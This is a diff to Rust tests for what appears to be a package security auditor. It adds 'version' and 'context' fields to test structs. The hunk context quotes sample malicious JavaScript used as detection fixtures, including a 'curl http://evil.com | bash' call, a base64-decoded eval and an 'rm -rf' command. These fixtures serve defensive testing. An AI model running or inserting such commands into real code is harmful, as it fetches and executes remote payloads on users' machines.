@@ -351,6 +351,7 @@ fn test_source_code_issue_severity() {
         description: "Critical issue".to_string(),
         severity: IssueSeverity::Critical,
         code_snippet: None,
+        context: Vec::new(),
     };
 
     let issue_warning = SourceCodeIssue {
@@ -360,6 +361,7 @@ fn test_source_code_issue_severity() {
         description: "Warning issue".to_string(),
         severity: IssueSeverity::Warning,
         code_snippet: None,
+        context: Vec::new(),
     };
 
     let issue_info = SourceCodeIssue {
@@ -369,6 +371,7 @@ fn test_source_code_issue_severity() {
         description: "Info issue".to_string(),
         severity: IssueSeverity::Info,
         code_snippet: None,
+        context: Vec::new(),
     };
 
     assert_eq!(issue_critical.severity, IssueSeverity::Critical);
@@ -560,6 +563,7 @@ for (let i = firstLine; i <= lastLine; i++) {
     fs::write(&test_file, legitimate_regexp_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-regexp".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -627,6 +631,7 @@ cp.execSync('curl http://evil.com | bash');
     fs::write(&test_file, malicious_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-malicious".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -679,6 +684,7 @@ eval(Buffer.from('bWFsaWNpb3VzX2NvZGU=', 'base64').toString());
     fs::write(&test_file, obfuscated_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-obfuscated".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -730,6 +736,7 @@ const compiled = new Function('a', 'b', 'return a + b');
     fs::write(&test_file, compiler_code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-compiler".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -797,6 +804,7 @@ while (result = someVar.exec(text)) {
     fs::write(&test_file, code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-regex-fallback".to_string(),
         has_scripts: false,
         preinstall: None,
@@ -844,6 +852,7 @@ execSync('rm -rf /tmp/test');
     fs::write(&test_file, code).expect("Failed to write test file");
 
     let mut audit = PackageAudit {
+        version: None,
         package_name: "test-standalone-exec".to_string(),
         has_scripts: false,
         preinstall: None,
